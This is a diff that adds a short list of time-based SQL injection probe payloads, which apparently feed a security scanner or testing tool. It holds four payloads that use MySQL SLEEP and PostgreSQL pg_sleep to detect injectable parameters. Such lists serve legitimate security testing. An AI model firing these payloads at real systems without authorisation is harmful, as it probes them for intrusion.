@@ -1,0 +1,5 @@
+# Curated baseline time-based SQL injection probes
+1' AND SLEEP(2)-- -
+1 AND SLEEP(2)-- -
+' OR SLEEP(2)#
+1' AND pg_sleep(2)-- -
